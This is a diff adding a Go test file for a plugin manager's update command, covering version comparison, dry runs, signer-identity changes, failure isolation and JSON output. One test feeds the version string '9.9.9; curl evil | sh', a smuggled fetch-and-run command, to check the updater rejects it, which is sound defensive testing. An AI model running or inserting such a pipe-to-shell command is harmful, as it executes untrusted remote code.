@@ -1,0 +1,342 @@
+package install
+
+import (
+	"bytes"
+	"context"
+	"encoding/json"
+	"errors"
+	"fmt"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+
+	"github.com/spf13/viper"
+
+	"github.com/privateerproj/privateer-sdk/internal/manifest"
+	"github.com/privateerproj/privateer-sdk/internal/oci"
+)
+
+// fakeInstaller stands in for FromStore: it records each "<coordinate>@<version>"
+// it is asked to install and, unless told to fail, adds the entry and its
+// binary the way a real install does.
+type fakeInstaller struct {
+	t      *testing.T
+	binDir string
+	calls  []string
+	fail   map[string]error
+}
+
+func (f *fakeInstaller) install(_ context.Context, w io.Writer, arg string) error {
+	f.calls = append(f.calls, arg)
+	if err := f.fail[arg]; err != nil {
+		return err
+	}
+	coord, version, _ := strings.Cut(arg, "@")
+	entry := grcEntry(coord, version)
+	writeTestFile(f.t, filepath.Join(f.binDir, entry.BinaryPath), "#!/bin/sh\n")
+	if err := manifest.Update(f.binDir, func(m *manifest.Manifest) error {
+		m.Add(entry)
+		return nil
+	}); err != nil {
+		return err
+	}
+	_, _ = fmt.Fprintf(w, "Successfully installed %s\n", arg)
+	return nil
+}
+
+// updateFixture installs entries and returns a hub stub and an installer
+// bound to the binaries dir.
+func updateFixture(t *testing.T, entries ...manifest.Plugin) (string, *stubHub, *fakeInstaller) {
+	t.Helper()
+	binDir := setupInstalled(t, entries)
+	return binDir, &stubHub{details: map[string]*oci.PluginDetail{}}, &fakeInstaller{t: t, binDir: binDir}
+}
+
+func runUpdate(t *testing.T, hub *stubHub, inst *fakeInstaller, opts UpdateOptions) (string, error) {
+	t.Helper()
+	var buf bytes.Buffer
+	err := update(context.Background(), &buf, updater{hub: hub, install: inst.install}, opts)
+	return buf.String(), err
+}
+
+func runUpdateJSON(t *testing.T, hub *stubHub, inst *fakeInstaller, opts UpdateOptions) ([]UpdateResult, error) {
+	t.Helper()
+	opts.JSON = true
+	out, err := runUpdate(t, hub, inst, opts)
+	var results []UpdateResult
+	if out != "" {
+		if jerr := json.Unmarshal([]byte(out), &results); jerr != nil {
+			t.Fatalf("output is not JSON: %v\n%s", jerr, out)
+		}
+	}
+	return results, err
+}
+
+func resultsByName(results []UpdateResult) map[string]UpdateResult {
+	out := make(map[string]UpdateResult, len(results))
+	for _, r := range results {
+		out[r.Name] = r
+	}
+	return out
+}
+
+func TestUpdate_InstallsNewerReleases(t *testing.T) {
+	github := manifest.Plugin{Name: "acme/released", Version: "1.0.0", BinaryPath: filepath.Join("released", "bin")}
+	binDir, hub, inst := updateFixture(t,
+		grcEntry("acme/scanner", "1.0.0"),
+		grcEntry("acme/current", "2.0.0"),
+		grcEntry("acme/gone", "1.0.0"),
+		manifest.Plugin{Name: "local/mine", Version: "local", BinaryPath: filepath.Join("local", "mine")},
+		github,
+	)
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.2.0", "1.0.0")
+	hub.details["acme/current"] = hubRecord("acme/current", testPin, "2.0.0")
+
+	out, err := runUpdate(t, hub, inst, UpdateOptions{})
+	if err != nil {
+		t.Fatalf("Update: %v\n%s", err, out)
+	}
+	if got := strings.Join(inst.calls, ","); got != "acme/scanner@1.2.0" {
+		t.Errorf("installed %q, want only acme/scanner@1.2.0", got)
+	}
+	if got := installedKeys(t, binDir); !strings.Contains(strings.Join(got, ","), "acme/scanner@1.0.0,acme/scanner@1.2.0") {
+		t.Errorf("expected the old version kept without --prune, got %v", got)
+	}
+	for _, want := range []string{
+		"Successfully installed acme/scanner@1.2.0",
+		"Updated acme/scanner 1.0.0 -> 1.2.0",
+		"acme/current 2.0.0 is up to date",
+		"Skipped acme/gone 1.0.0: not published on grc.store",
+		"Skipped local/mine local: installed with --local",
+		"Skipped acme/released 1.0.0: not installed from grc.store",
+		"1 updated, 1 up to date, 3 skipped.",
+	} {
+		if !strings.Contains(out, want) {
+			t.Errorf("expected %q in:\n%s", want, out)
+		}
+	}
+	// The install progress comes before the result line for that plugin.
+	if strings.Index(out, "Successfully installed") > strings.Index(out, "Updated acme/scanner") {
+		t.Errorf("expected install progress before its result:\n%s", out)
+	}
+}
+
+func TestUpdate_ComparesLatestInstalledVersion(t *testing.T) {
+	_, hub, inst := updateFixture(t, grcEntry("acme/scanner", "1.0.0"), grcEntry("acme/scanner", "1.10.0"))
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.10.0", "1.9.0", "1.0.0")
+
+	results, err := runUpdateJSON(t, hub, inst, UpdateOptions{})
+	if err != nil {
+		t.Fatalf("Update: %v", err)
+	}
+	if len(results) != 1 || results[0].Status != UpdateStatusUpToDate || results[0].From != "1.10.0" {
+		t.Errorf("expected 1.10.0 to be up to date, got %+v", results)
+	}
+	if len(inst.calls) != 0 {
+		t.Errorf("expected no install, got %v", inst.calls)
+	}
+}
+
+func TestUpdate_DryRunChangesNothing(t *testing.T) {
+	binDir, hub, inst := updateFixture(t, grcEntry("acme/scanner", "1.0.0"))
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.2.0", "1.0.0")
+	before, err := os.ReadFile(filepath.Join(binDir, "plugins.json"))
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	out, err := runUpdate(t, hub, inst, UpdateOptions{DryRun: true})
+	if err != nil {
+		t.Fatalf("Update: %v", err)
+	}
+	if len(inst.calls) != 0 {
+		t.Errorf("dry run installed %v", inst.calls)
+	}
+	after, _ := os.ReadFile(filepath.Join(binDir, "plugins.json"))
+	if !bytes.Equal(before, after) {
+		t.Error("dry run changed plugins.json")
+	}
+	for _, want := range []string{"Would update acme/scanner 1.0.0 -> 1.2.0", "1 to update (dry run, nothing changed)."} {
+		if !strings.Contains(out, want) {
+			t.Errorf("expected %q in:\n%s", want, out)
+		}
+	}
+}
+
+// A changed signer identity is not attempted, and does not stop the rest.
+func TestUpdate_IdentityChangedIsNotAttempted(t *testing.T) {
+	_, hub, inst := updateFixture(t, grcEntry("acme/rotated", "1.0.0"), grcEntry("acme/scanner", "1.0.0"))
+	hub.details["acme/rotated"] = hubRecord("acme/rotated", "keyless:https://other.example#new.yml", "2.0.0", "1.0.0")
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.2.0", "1.0.0")
+
+	out, err := runUpdate(t, hub, inst, UpdateOptions{})
+	if !errors.Is(err, ErrUpdateFailed) || !strings.Contains(err.Error(), "acme/rotated") {
+		t.Fatalf("expected ErrUpdateFailed naming acme/rotated, got %v", err)
+	}
+	if got := strings.Join(inst.calls, ","); got != "acme/scanner@1.2.0" {
+		t.Errorf("installed %q, want only acme/scanner@1.2.0", got)
+	}
+	for _, want := range []string{
+		`Not updating acme/rotated 1.0.0: grc.store now declares signer "keyless:https://other.example#new.yml"`,
+		"verify the rotation with the publisher before re-pinning",
+		"Updated acme/scanner 1.0.0 -> 1.2.0",
+		"1 updated, 1 failed.",
+	} {
+		if !strings.Contains(out, want) {
+			t.Errorf("expected %q in:\n%s", want, out)
+		}
+	}
+	if strings.Contains(out, "uninstall") {
+		t.Errorf("advice must not suggest uninstalling, which drops the pin:\n%s", out)
+	}
+}
+
+func TestUpdate_FailuresDoNotStopOthers(t *testing.T) {
+	_, hub, inst := updateFixture(t,
+		grcEntry("acme/broken", "1.0.0"),
+		grcEntry("acme/scanner", "1.0.0"),
+		grcEntry("acme/unreachable", "1.0.0"),
+	)
+	hub.details["acme/broken"] = hubRecord("acme/broken", testPin, "1.1.0", "1.0.0")
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.2.0", "1.0.0")
+	hub.errs = map[string]error{"acme/unreachable": errors.New("connection refused")}
+	inst.fail = map[string]error{"acme/broken@1.1.0": errors.New("verifying acme/broken:1.1.0: signature mismatch")}
+
+	results, err := runUpdateJSON(t, hub, inst, UpdateOptions{})
+	if !errors.Is(err, ErrUpdateFailed) {
+		t.Fatalf("expected ErrUpdateFailed, got %v", err)
+	}
+	if !strings.Contains(err.Error(), "acme/broken, acme/unreachable") {
+		t.Errorf("expected both failures named, got %v", err)
+	}
+	got := resultsByName(results)
+	if r := got["acme/broken"]; r.Status != UpdateStatusFailed || !strings.Contains(r.Reason, "signature mismatch") || r.To != "1.1.0" {
+		t.Errorf("acme/broken: %+v", r)
+	}
+	if r := got["acme/unreachable"]; r.Status != UpdateStatusFailed || !strings.Contains(r.Reason, "could not check grc.store: connection refused") {
+		t.Errorf("acme/unreachable: %+v", r)
+	}
+	if r := got["acme/scanner"]; r.Status != UpdateStatusUpdated || r.To != "1.2.0" {
+		t.Errorf("acme/scanner: %+v", r)
+	}
+}
+
+// Hub data is untrusted: a latest version that is not semver is never
+// installed.
+func TestUpdate_RejectsNonSemverLatest(t *testing.T) {
+	_, hub, inst := updateFixture(t, grcEntry("acme/scanner", "1.0.0"))
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "9.9.9; curl evil | sh", "1.0.0")
+
+	results, err := runUpdateJSON(t, hub, inst, UpdateOptions{})
+	if !errors.Is(err, ErrUpdateFailed) {
+		t.Fatalf("expected ErrUpdateFailed, got %v", err)
+	}
+	if len(inst.calls) != 0 {
+		t.Errorf("installed %v from a non-semver version", inst.calls)
+	}
+	if len(results) != 1 || results[0].Status != UpdateStatusFailed || results[0].To != "" {
+		t.Errorf("unexpected result %+v", results)
+	}
+}
+
+func TestUpdate_NamedPlugins(t *testing.T) {
+	_, hub, inst := updateFixture(t, grcEntry("acme/scanner", "1.0.0"), grcEntry("acme/other", "1.0.0"))
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.2.0", "1.0.0")
+	hub.details["acme/other"] = hubRecord("acme/other", testPin, "1.5.0", "1.0.0")
+
+	results, err := runUpdateJSON(t, hub, inst, UpdateOptions{Plugins: []string{"acme/other", "acme/other"}})
+	if err != nil {
+		t.Fatalf("Update: %v", err)
+	}
+	if len(results) != 1 || results[0].Name != "acme/other" || strings.Join(inst.calls, ",") != "acme/other@1.5.0" {
+		t.Errorf("expected only acme/other updated, got %+v and %v", results, inst.calls)
+	}
+
+	inst.calls = nil
+	_, err = runUpdate(t, hub, inst, UpdateOptions{Plugins: []string{"acme/scanner", "acme/missing"}})
+	if !errors.Is(err, ErrNotInstalled) || !strings.Contains(err.Error(), "acme/missing") {
+		t.Errorf("expected ErrNotInstalled for acme/missing, got %v", err)
+	}
+	if len(inst.calls) != 0 {
+		t.Errorf("expected nothing installed when an argument is not installed, got %v", inst.calls)
+	}
+}
+
+func TestUpdate_JSONHasNoProgressText(t *testing.T) {
+	_, hub, inst := updateFixture(t, grcEntry("acme/scanner", "1.0.0"))
+	hub.details["acme/scanner"] = hubRecord("acme/scanner", testPin, "1.2.0", "1.0.0")
+
+	out, err := runUpdate(t, hub, inst, UpdateOptions{JSON: true})
+	if err != nil {
+		t.Fatalf("Update: %v", err)
+	}
+	if strings.Contains(out, "Successfully installed") {
+		t.Errorf("install progress leaked into JSON:\n%s", out)
+	}
+	var results []UpdateResult
+	if err := json.Unmarshal([]byte(out), &results); err != nil {
+		t.Fatalf("not JSON: %v\n%s", err, out)
+	}
+	want := UpdateResult{Name: "acme/scanner", From: "1.0.0", To: "1.2.0", Status: UpdateStatusUpdated}
+	if len(results) != 1 || results[0] != want {
+		t.Errorf("got %+v, want %+v", results, want)
+	}
+}
+
+func TestUpdate_NothingInstalled(t *testing.T) {
+	binDir, hub, inst := updateFixture(t)
+	out, err := runUpdate(t, hub, inst, UpdateOptions{})
+	if err != nil || !strings.Contains(out, "No plugins installed in "+binDir) {
+		t.Errorf("got %q, %v", out, err)
+	}
+	results, err := runUpdateJSON(t, hub, inst, UpdateOptions{})
+	if err != nil || results == nil || len(results) != 0 {
+		t.Errorf("expected an empty JSON list, got %#v, %v", results, err)
+	}
+}
+
+func TestUpdate_MalformedManifest(t *testing.T) {
+	binDir, hub, inst := updateFixture(t)
+	writeOutdatedFile(t, filepath.Join(binDir, "plugins.json"), "{not json")
+	if _, err := runUpdate(t, hub, inst, UpdateOptions{}); err == nil || !strings.Contains(err.Error(), "loading plugin manifest") {
+		t.Errorf("expected a manifest error, got %v", err)
+	}
+}
+
+// Update wires the real hub client and installer: a plugin the hub does not
+// list is skipped, and one it does goes on to the real install, which fails
+// here because the test hub serves no OCI registry.
+func TestUpdate_AgainstHubAPI(t *testing.T) {
+	setupInstalled(t, []manifest.Plugin{grcEntry("acme/scanner", "1.0.0"), grcEntry("acme/gone", "1.0.0")})
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path != "/v1/plugins/acme/scanner" {
+			w.WriteHeader(http.StatusNotFound)
+			return
+		}
+		_, _ = fmt.Fprintf(w, `{"namespace":"acme","plugin_id":"scanner","latest_version":"1.2.0","signer_identity":%q,
+			"releases":[{"version":"1.2.0","signed":true},{"version":"1.0.0","signed":true}]}`, testPin)
+	}))
+	t.Cleanup(srv.Close)
+	viper.Set("hub-url", srv.URL)
+
+	var buf bytes.Buffer
+	err := Update(context.Background(), &buf, UpdateOptions{JSON: true})
+	var results []UpdateResult
+	if jerr := json.Unmarshal(buf.Bytes(), &results); jerr != nil {
+		t.Fatalf("not JSON: %v\n%s", jerr, buf.String())
+	}
+	got := resultsByName(results)
+	if r := got["acme/gone"]; r.Status != UpdateStatusSkipped {
+		t.Errorf("acme/gone: %+v", r)
+	}
+	if r := got["acme/scanner"]; r.Status != UpdateStatusFailed || r.To != "1.2.0" {
+		t.Errorf("acme/scanner: expected the real install to be attempted and fail, got %+v", r)
+	}
+	if !errors.Is(err, ErrUpdateFailed) {
+		t.Errorf("expected ErrUpdateFailed, got %v", err)
+	}
+}
